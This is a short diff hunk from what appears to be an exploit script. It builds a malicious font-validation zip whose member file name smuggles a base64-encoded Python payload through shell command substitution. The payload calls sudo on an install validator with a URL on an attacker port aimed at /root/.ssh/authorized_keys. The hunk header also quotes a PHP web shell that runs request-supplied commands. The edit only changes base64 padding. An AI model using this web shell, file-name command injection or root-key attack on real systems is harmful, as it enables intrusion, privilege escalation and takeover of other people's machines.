@@ -232,7 +232,7 @@ VariaType output: <?php echo shell_exec($_REQUEST["cmd"]);?>]]]]><![CDATA[>]]></
                 "subprocess.run(['sudo','/usr/bin/python3','/opt/font-tools/install_validator.py',"
                 f"'http://{HOST_GATEWAY}:{ATTACKER_PORT}/%2Froot%2F.ssh%2Fauthorized_keys'],check=True)"
             )
-            encoded = base64.urlsafe_b64encode(payload.encode()).decode().rstrip("=")
+            encoded = base64.urlsafe_b64encode(payload.encode()).decode()
             member = f"""$(python3 -c "import base64;exec(base64.urlsafe_b64decode('{encoded}'))").ttf"""
             archive = tmp / "font-validation.zip"
             with zipfile.ZipFile(archive, "w", compression=zipfile.ZIP_DEFLATED) as zf:
